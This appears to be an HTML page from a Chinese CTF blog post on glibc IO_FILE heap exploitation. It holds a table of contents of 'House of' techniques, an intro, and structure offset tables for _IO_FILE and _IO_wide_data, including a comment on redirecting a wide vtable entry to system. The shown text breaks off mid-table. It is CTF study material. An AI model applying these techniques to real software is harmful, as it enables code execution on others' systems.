@@ -1,0 +1,1083 @@
+  <!DOCTYPE html>
+  <html lang="zh-CN"  
+      data-theme-mode="auto"
+  >
+  <head>
+  <meta charset="utf-8">
+    <script async src="https://www.googletagmanager.com/gtag/js?id=G-LMV367JHNS"></script>
+  <script data-pjax>
+    window.dataLayer = window.dataLayer || [];
+
+    function gtag() {
+      dataLayer.push(arguments);
+    }
+
+    gtag('js', new Date());
+    gtag('config', 'G-LMV367JHNS');
+  </script>
+
+  
+  
+  <script>window.REIMU_CONFIG = {};window.REIMU_CONFIG.icon_font = '4552607_ex15nbittbh';window.REIMU_CONFIG.clipboard_tips = {"success":{"zh-CN":"复制成功 (*^▽^*)"},"fail":{"zh-CN":"复制失败 (ﾟ⊿ﾟ)ﾂ"},"copyright":{"enable":false,"count":50,"license_type":"by-nc-sa"}};window.REIMU_CONFIG.clipboard_tips.copyright.content = '本博客所有文章除特别声明外，均采用 BY-NC-SA 许可协议。转载请注明出处！';window.REIMU_CONFIG.anchor_icon = '23';window.REIMU_CONFIG.code_block = {"expand":true};window.REIMU_CONFIG.base = 'https://idcm-svg.github.io/HFTTC.github.io';window.REIMU_CONFIG.relative = '/HFTTC.github.io/';</script>
+  <title>
+    IO_FILE 系列：堆 pwn 利用集结 | HFTTC&#39;s Blog
+  </title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="preload" as="style" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap"><link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap" media="print" onload="this.media='all'">
+    <link rel="preload" href="//at.alicdn.com/t/c/font_4552607_ex15nbittbh.woff2" as="font" type="font/woff2" crossorigin="anonymous">
+    
+<link rel="stylesheet" href="/HFTTC.github.io/css/loader.css">
+
+    <meta name="description" content="最近在复习堆 pwn，总结的时候以写过的题目复习为主，或有疏漏，之后会逐步完善。文章内容主要是一些模版和运用方法，会减少一些基础描述，或许有一定的基础能够有更好的阅读体验感。  _IO_FILE 的基础知识_IO_FILE首先复习一下 __IO_FILE 结构体：通过 chain 域链接 stderr、stdout、stdin 的链表，链表的表头是 __IO_list_all，stderr，std">
+<meta property="og:type" content="article">
+<meta property="og:title" content="IO_FILE 系列：堆 pwn 利用集结">
+<meta property="og:url" content="https://idcm-svg.github.io/HFTTC.github.io/2026/12/08/iofile-heap-arsenal/index.html">
+<meta property="og:site_name" content="HFTTC&#39;s Blog">
+<meta property="og:description" content="最近在复习堆 pwn，总结的时候以写过的题目复习为主，或有疏漏，之后会逐步完善。文章内容主要是一些模版和运用方法，会减少一些基础描述，或许有一定的基础能够有更好的阅读体验感。  _IO_FILE 的基础知识_IO_FILE首先复习一下 __IO_FILE 结构体：通过 chain 域链接 stderr、stdout、stdin 的链表，链表的表头是 __IO_list_all，stderr，std">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/001.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/002.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/003.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/004.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/005.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/006.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/007.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/008.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/009.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/010.png">
+<meta property="article:published_time" content="2026-12-07T18:00:44.000Z">
+<meta property="article:modified_time" content="2026-12-07T18:49:57.385Z">
+<meta property="article:author" content="HFTTC">
+<meta property="article:tag" content="fsop">
+<meta property="article:tag" content="heap">
+<meta property="article:tag" content="iofile">
+<meta property="article:tag" content="pwn">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/iofile-heap-arsenal/001.png">
+    <link rel="canonical" href="https://idcm-svg.github.io/HFTTC.github.io/2026/12/08/iofile-heap-arsenal/">
+      <meta name="keywords" content="南阳理工学院, 网络安全, 软件安全, 计软, CTF, Pwn, Binary">
+    <link rel="alternate" href="/HFTTC.github.io/atom.xml" title="HFTTC's Blog" type="application/atom+xml">
+    <link rel="shortcut icon" href="/HFTTC.github.io/images/favicon.ico">
+  
+<link rel="stylesheet" href="/HFTTC.github.io/css/style.css">
+
+  <link rel="preload" as="style" onload="this.onload=null;this.rel='stylesheet'" href="https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.css" integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei+Zx/1oA/0l8ysE" crossorigin="anonymous">
+    
+<script src="https://npm.webcache.cn/pace-js@1.2.4/pace.min.js" integrity="sha384-k6YtvFUEIuEFBdrLKJ3YAUbBki333tj1CSUisai5Cswsg9wcLNaPzsTHDswp4Az8" crossorigin="anonymous"></script>
+
+    
+<link rel="stylesheet" href="https://npm.webcache.cn/@reimujs/aos@0.1.2/dist/aos.css" integrity="sha384-GMRP93c6Hkz9JVKGAuRR3nTS7M07RwPgTFenXiosjq2VbVgvdDNcz1g6Mkj8AONa" crossorigin="anonymous">
+
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"WebPage","name":"IO_FILE 系列：堆 pwn 利用集结 | HFTTC's Blog","headline":"IO_FILE 系列：堆 pwn 利用集结","description":"心之所向，无问西东","url":"https://idcm-svg.github.io/HFTTC.github.io/2026/12/08/iofile-heap-arsenal/","inLanguage":"zh-CN"}</script>
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+      <div id='loader'>
+    <div class="loading-left-bg loading-bg"></div>
+    <div class="loading-right-bg loading-bg"></div>
+    <div class="spinner-box">
+      <div class="loading-taichi rotate">
+          <svg width="150" height="150" viewBox="0 0 1024 1024" class="icon" version="1.1" xmlns="https://www.w3.org/2000/svg" shape-rendering="geometricPrecision">
+            <path d="M303.5 432A80 80 0 0 1 291.5 592A80 80 0 0 1 303.5 432z" fill="var(--red-1, #ff5252)" />
+            <path d="M512 65A447 447 0 0 1 512 959L512 929A417 417 0 0 0 512 95A417 417 0 0 0 512 929L512 959A447 447 0 0 1 512 65z 
+           M512 95A417 417 0 0 1 929 512A208.5 208.5 0 0 1 720.5 720.5L720.5 592A80 80 0 0 0 720.5 432A80 80 0 0 0 720.5 592L720.5 720.5A208.5 208.5 0 0 1 512 512A208.5 208.5 0 0 0 303.5 303.5A208.5 208.5 0 0 0 95 512A417 417 0 0 1 512 95z" fill="var(--red-1, #ff5252)" />
+          </svg>
+      </div>
+      <div class="loading-word">少女祈祷中...</div>
+    </div>
+  </div>
+  <script>
+    var time = null;
+    var loaderEl = document.getElementById('loader');
+    var startLoading = () => {
+      time = Date.now();
+      loaderEl.classList.remove("loading");
+    }
+    var hideLoader = () => {
+      document.body.style.overflow = 'auto';
+      loader.classList.add('loading');
+    };
+
+    var endLoading = () => {
+      if (!time) {
+        hideLoader();
+      } else {
+        if (Date.now() - time > 500) {
+          time = null;
+          hideLoader();
+        } else {
+          setTimeout(endLoading, 500 - (Date.now() - time));
+          time = null;
+        }
+      }
+    }
+    window.addEventListener('DOMContentLoaded', endLoading);
+    loaderEl.addEventListener('click', endLoading);
+  </script>
+<div id="copy-tooltip"></div>
+<div id="heatmap-tooltip"></div>
+
+
+    <div id="container">
+      <div id="wrap">
+        <div id="header-nav">
+  <nav id="main-nav" aria-label="Primary navigation">
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">首页</span>
+          </a>
+          <div class="main-nav-dropdown-wrap">
+            <a class="main-nav-link-wrap" href="/HFTTC.github.io/catalog" aria-haspopup="true">
+                <div class="main-nav-icon icon rotate">
+                    &#xe62b;
+                </div>
+              <span class="main-nav-link">目录</span>
+            </a>
+            <div class="main-nav-dropdown-menu" role="menu">
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/catalog/" role="menuitem">知识总目录</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/pwn/" role="menuitem">pwn知识集结</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/iot/" role="menuitem">IOT</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/kernel/" role="menuitem">Kernel</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/ai/" role="menuitem">AI</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/android/" role="menuitem">安卓逆向</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/intranet/" role="menuitem">内网渗透</a>
+            </div>
+          </div>
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/notice">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">公告</span>
+          </a>
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/friend">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">友链</span>
+          </a>
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/archives">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">归档</span>
+          </a>
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/about">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">关于</span>
+          </a>
+    <a id="main-nav-toggle" class="nav-icon" aria-label="Toggle navigation" role="button"></a>
+  </nav>
+  <nav id="sub-nav" aria-label="Secondary navigation">
+      <a id="nav-rss-link" class="nav-icon" href="/HFTTC.github.io/atom.xml" title="RSS 订阅" aria-label="RSS 订阅" target="_blank"></a>
+      <a id="nav-search-btn" class="nav-icon popup-trigger" title="搜索" aria-label="搜索"></a>
+  </nav>
+</div>
+<header id="header" aria-label="Site header">
+    <picture></picture>
+    <img  fetchpriority="high" src="/HFTTC.github.io/images/pwn/covers/iofile-heap-arsenal.jpg" alt="IO_FILE 系列：堆 pwn 利用集结">
+  <div id="header-outer">
+    <div id="header-title">
+          <span id="logo">
+            <h1 data-aos="slide-up">IO_FILE 系列：堆 pwn 利用集结</h1>
+          </span>
+        <h2 id="subtitle-wrap" data-aos="slide-down">
+        </h2>
+    </div>
+  </div>
+</header>
+
+        <div id="content" aria-label="Page content"  class="sidebar-right" >
+          <aside id="sidebar" aria-label="Sidebar">
+  <div class="sidebar-wrapper-container sticky">
+  <div class="sidebar-wrapper">
+    <div class="sidebar-wrap" data-aos="fade-up">
+          <div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class" >
+    <ol class="toc"><li class="toc-item toc-level-3"><a class="toc-link" href="#IO-FILE-%E7%9A%84%E5%9F%BA%E7%A1%80%E7%9F%A5%E8%AF%86"><span class="toc-number">1.</span> <span class="toc-text">_IO_FILE 的基础知识</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#IO-FILE"><span class="toc-number">1.1.</span> <span class="toc-text">_IO_FILE</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#IO-wide-data"><span class="toc-number">1.2.</span> <span class="toc-text">_IO_wide_data</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#IO-jump-t"><span class="toc-number">1.3.</span> <span class="toc-text">_IO_jump_t</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#FSOP%EF%BC%9A"><span class="toc-number">1.4.</span> <span class="toc-text">FSOP：</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#IO-2-1-stdout-%E6%B3%84%E9%9C%B2-libc-base%EF%BC%9A"><span class="toc-number">2.</span> <span class="toc-text">IO_2_1_stdout 泄露 libc_base：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF-%E4%BE%8B-2021%E9%95%BF%E5%9F%8E%E6%9D%AF-K1ng-in-h3Ap-I%EF%BC%9A"><span class="toc-number">2.1.</span> <span class="toc-text">利用背景-例[2021长城杯]K1ng_in_h3Ap_I：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#IO-2-1-stdout"><span class="toc-number">2.1.1.</span> <span class="toc-text">IO_2_1_stdout</span></a></li></ol></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Orange"><span class="toc-number">3.</span> <span class="toc-text">House_Of_Orange</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E8%A6%81%E6%B1%82%EF%BC%9A"><span class="toc-number">3.1.</span> <span class="toc-text">利用要求：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E4%BB%A5houseoforange-hitcon-2016-%E4%B8%BA%E4%BE%8B%EF%BC%8C%E8%AF%B4%E4%B8%80%E4%B8%8B-house-of-orange-%E8%A7%A6%E5%8F%91%E6%B5%81%E7%A8%8B%E2%80%98"><span class="toc-number">3.1.1.</span> <span class="toc-text">以houseoforange_hitcon_2016 为例，说一下 house_of_orange 触发流程‘</span></a></li></ol></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Apple2"><span class="toc-number">4.</span> <span class="toc-text">House_Of_Apple2</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%9D%A1%E4%BB%B6%EF%BC%9A"><span class="toc-number">4.1.</span> <span class="toc-text">利用条件：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%80%9D%E8%B7%AF%EF%BC%9A"><span class="toc-number">4.2.</span> <span class="toc-text">利用思路：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E4%BE%8B-1%EF%BC%9A-LitCTF2024-heap-2-35"><span class="toc-number">4.2.1.</span> <span class="toc-text">例 1：[LitCTF2024]heap-2.35</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#%E4%BE%8B-2%EF%BC%9Aqwbs8-baby-heap"><span class="toc-number">4.2.2.</span> <span class="toc-text">例 2：qwbs8_baby_heap</span></a></li></ol></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Banana%EF%BC%9A"><span class="toc-number">5.</span> <span class="toc-text">House_Of_Banana：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-banana-%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF%EF%BC%9A"><span class="toc-number">5.1.</span> <span class="toc-text">House_of_banana 利用背景：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-banana-%E5%88%A9%E7%94%A8%E6%9D%A1%E4%BB%B6%EF%BC%9A"><span class="toc-number">5.2.</span> <span class="toc-text">House_of_banana 利用条件：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-banana-%E5%88%A9%E7%94%A8%E5%88%86%E6%9E%90%EF%BC%9A"><span class="toc-number">5.3.</span> <span class="toc-text">House_of_banana 利用分析：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#l-info-DT-FINI-ARRAY-%EF%BC%9A"><span class="toc-number">5.4.</span> <span class="toc-text">l_info[DT_FINI_ARRAY]：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#l-info-DT-FINI-ARRAYSZ-%EF%BC%9A"><span class="toc-number">5.4.1.</span> <span class="toc-text">l_info[DT_FINI_ARRAYSZ]：</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B%EF%BC%9ACTFSHOW-%E5%85%83%E6%97%A6%E6%B0%B4%E5%8F%8B%E6%9D%AF-2024-Heap-Harmony-Festivity"><span class="toc-number">5.5.</span> <span class="toc-text">例：CTFSHOW_元旦水友杯_2024_Heap_Harmony_Festivity</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E7%AE%80%E5%8D%95%E8%A7%A3%E9%87%8A-linkmap-%E4%B8%AD%E4%BC%AA%E9%80%A0%E7%9A%84%E6%95%B0%E6%8D%AE%EF%BC%9A"><span class="toc-number">5.5.1.</span> <span class="toc-text">简单解释 linkmap 中伪造的数据：</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E9%93%BE%EF%BC%9A"><span class="toc-number">5.6.</span> <span class="toc-text">利用链：</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Kiwi%EF%BC%9A"><span class="toc-number">6.</span> <span class="toc-text">House Of Kiwi：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-Kiwi-%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF"><span class="toc-number">6.1.</span> <span class="toc-text">House of Kiwi 利用背景</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E5%8E%9F%E7%90%86%EF%BC%9A"><span class="toc-number">6.2.</span> <span class="toc-text">利用原理：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E8%A7%A6%E5%8F%91-malloc-assert"><span class="toc-number">6.2.1.</span> <span class="toc-text">触发 malloc_assert</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#malloc-assert"><span class="toc-number">6.2.2.</span> <span class="toc-text">malloc_assert</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#kiwi%E5%88%A9%E7%94%A8%E6%96%B9%E6%B3%95%E6%80%BB%E7%BB%93"><span class="toc-number">6.3.</span> <span class="toc-text">kiwi利用方法总结</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%B8%BE%E4%B8%AA%E4%BE%8B%E5%AD%90%EF%BC%9Anepctf-2021-NULL-FXCK"><span class="toc-number">6.4.</span> <span class="toc-text">举个例子：nepctf-2021 NULL_FXCK</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Cat%EF%BC%9A"><span class="toc-number">7.</span> <span class="toc-text">House Of Cat：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#House-Of-Cat-%E7%9A%84%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF%EF%BC%9A"><span class="toc-number">7.1.</span> <span class="toc-text">House Of Cat 的利用背景：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-cat-%E5%A4%A7%E8%87%B4%E5%88%A9%E7%94%A8%E8%8C%83%E5%9B%B4%EF%BC%9A"><span class="toc-number">7.2.</span> <span class="toc-text">House of cat 大致利用范围：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-cat-%E5%88%A9%E7%94%A8%E5%8E%9F%E7%90%86%EF%BC%9A"><span class="toc-number">7.3.</span> <span class="toc-text">House of cat 利用原理：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E8%A7%A6%E5%8F%91-malloc-assert%EF%BC%9A"><span class="toc-number">7.3.1.</span> <span class="toc-text">触发 malloc_assert：</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B%EF%BC%9A-%E5%BC%BA%E7%BD%91%E6%9D%AF2022-house-of-cat"><span class="toc-number">7.4.</span> <span class="toc-text">例：[强网杯2022]house_of_cat</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B%EF%BC%9A%E7%A5%9E%E4%B9%8B%E4%B8%80%E6%89%8B%EF%BC%9A"><span class="toc-number">7.5.</span> <span class="toc-text">例：神之一手：</span></a></li></ol></li></ol>
+</div>
+</div>
+          <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img data-src="/HFTTC.github.io/avatar/head.jpg" data-sizes="auto" alt="HFTTC" class="lazyload">
+  <div class="sidebar-author-name">HFTTC</div>
+  <div class="sidebar-description">心之所向，无问西东</div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div>
+    <div class="sidebar-state-number">163</div>
+  </div>
+</div>
+<div class="sidebar-social" >
+    <div class="icon-github sidebar-social-icon">
+      <a href=https://github.com/IDCM-svg itemprop="url" target="_blank" aria-label="github" rel="noopener nofollow noreferrer"></a>
+    </div>
+</div>
+<div class="sidebar-menu">
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/" aria-label="首页"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">首页</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/catalog" aria-label="目录"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">目录</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/notice" aria-label="公告"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">公告</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/friend" aria-label="友链"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">友链</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/archives" aria-label="归档"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">归档</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/about" aria-label="关于"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">关于</div>
+      </div>
+</div>
+</div>
+          <div class="sidebar-btn-wrapper" style="position:static">
+            <div class="sidebar-toc-btn current"></div>
+            <div class="sidebar-common-btn"></div>
+          </div>
+    </div>
+  </div>
+  <div class="sidebar-widget">
+  </div>
+  </div>
+</aside>
+
+          <section id="main" aria-label="Main content"><article id="post-iofile-heap-arsenal" class="h-entry article" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-inner" data-aos="fade-up">
+    <div class="article-meta">
+      <div class="article-date">
+  <span class="article-date-link icon-calendar" data-aos="zoom-in">
+    <time datetime="2026-12-07T18:00:44.000Z" itemprop="datePublished">2026-12-08</time>
+    <time style="display: none;" id="post-update-time">2026-12-08</time>
+  </span>
+    <span class="article-date-link icon-calendar-plus" data-aos="zoom-in">
+      <time datetime="2026-12-07T18:49:57.385Z" itemprop="dateModified">2026-12-08</time>
+    </span>
+</div>
+
+    </div>
+    
+    <div class="hr-line"></div>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+        <p>最近在复习堆 pwn，总结的时候以写过的题目复习为主，或有疏漏，之后会逐步完善。文章内容主要是一些模版和运用方法，会减少一些基础描述，或许有一定的基础能够有更好的阅读体验感。</p>
+<hr>
+<h3 id="IO-FILE-的基础知识"><a href="#IO-FILE-的基础知识" class="headerlink" title="_IO_FILE 的基础知识"></a>_IO_FILE 的基础知识</h3><h5 id="IO-FILE"><a href="#IO-FILE" class="headerlink" title="_IO_FILE"></a>_IO_FILE</h5><p>首先复习一下 __IO_FILE 结构体：通过 chain 域链接 stderr、stdout、stdin 的链表，链表的表头是 __IO_list_all，stderr，stdout，stdin，进程内所有的 __IO_FILE 结构会使用 chain 域互相连接形成一个链表，这个链表的头部由 __IO_list_all 维护，是程序启动时打开的文件流。__IO_FILE 结构体定义在 libio.h 文件当中，gdb 查看结构体可以使用命令：p *__IO_list_all。</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/001.png"></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># ============ 表 1：struct _IO_FILE（总长 0xd8，位于 chunk_addr）============</span></span><br><span class="line"><span class="comment"># 偏移  | 字段</span></span><br><span class="line"><span class="comment"># ------+-------------------------</span></span><br><span class="line"><span class="comment"># 0x00  | int _flags</span></span><br><span class="line"><span class="comment"># 0x04  | (对齐填充)</span></span><br><span class="line"><span class="comment"># 0x08  | char *_IO_read_ptr</span></span><br><span class="line"><span class="comment"># 0x10  | _IO_read_end</span></span><br><span class="line"><span class="comment"># 0x18  | _IO_read_base</span></span><br><span class="line"><span class="comment"># 0x20  | _IO_write_base</span></span><br><span class="line"><span class="comment"># 0x28  | _IO_write_ptr</span></span><br><span class="line"><span class="comment"># 0x30  | _IO_write_end</span></span><br><span class="line"><span class="comment"># 0x38  | _IO_buf_base</span></span><br><span class="line"><span class="comment"># 0x40  | _IO_buf_end</span></span><br><span class="line"><span class="comment"># 0x48  | _IO_save_base</span></span><br><span class="line"><span class="comment"># 0x50  | _IO_backup_base</span></span><br><span class="line"><span class="comment"># 0x58  | _IO_save_end</span></span><br><span class="line"><span class="comment"># 0x60  | _markers</span></span><br><span class="line"><span class="comment"># 0x68  | _chain</span></span><br><span class="line"><span class="comment"># 0x70  | _fileno</span></span><br><span class="line"><span class="comment"># 0x74  | _flags2</span></span><br><span class="line"><span class="comment"># 0x78  | _old_offset</span></span><br><span class="line"><span class="comment"># 0x80  | _cur_column</span></span><br><span class="line"><span class="comment"># 0x82  | _vtable_offset</span></span><br><span class="line"><span class="comment"># 0x83  | _shortbuf[1]</span></span><br><span class="line"><span class="comment"># 0x88  | _lock</span></span><br><span class="line"><span class="comment"># 0x90  | _offset</span></span><br><span class="line"><span class="comment"># 0x98  | _codecvt (指针)</span></span><br><span class="line"><span class="comment"># 0xa0  | _wide_data</span></span><br><span class="line"><span class="comment"># 0xa8  | _freeres_list</span></span><br><span class="line"><span class="comment"># 0xb0  | _freeres_buf</span></span><br><span class="line"><span class="comment"># 0xb8  | __pad5</span></span><br><span class="line"><span class="comment"># 0xc0  | _mode</span></span><br><span class="line"><span class="comment"># 0xc4  | _unused2[20]</span></span><br><span class="line"><span class="comment"># 0xd8  | vtable (_IO_FILE_plus)</span></span><br><span class="line"><span class="comment"># ============================================================</span></span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="comment"># ============================================================</span></span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="comment"># ============================================================</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 三级挂载: _IO_FILE._wide_data(0xa0) -&gt; _IO_wide_data._wide_vtable(0xe0)</span></span><br><span class="line"><span class="comment">#         -&gt; _IO_jump_t.__doallocate(0x68) = system</span></span><br></pre></td></tr></table></figure>
+
+<h5 id="IO-wide-data"><a href="#IO-wide-data" class="headerlink" title="_IO_wide_data"></a>_IO_wide_data</h5><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># ============ 表 2：struct _IO_wide_data（总长 0xe8，位于 chunk_addr+0x100）============</span></span><br><span class="line"><span class="comment"># 偏移  | 字段</span></span><br><span class="line"><span class="comment"># ------+-------------------------------</span></span><br><span class="line"><span class="comment"># 0x00  | _IO_read_ptr</span></span><br><span class="line"><span class="comment"># 0x08  | _IO_read_end</span></span><br><span class="line"><span class="comment"># 0x10  | _IO_read_base</span></span><br><span class="line"><span class="comment"># 0x18  | _IO_write_base</span></span><br><span class="line"><span class="comment"># 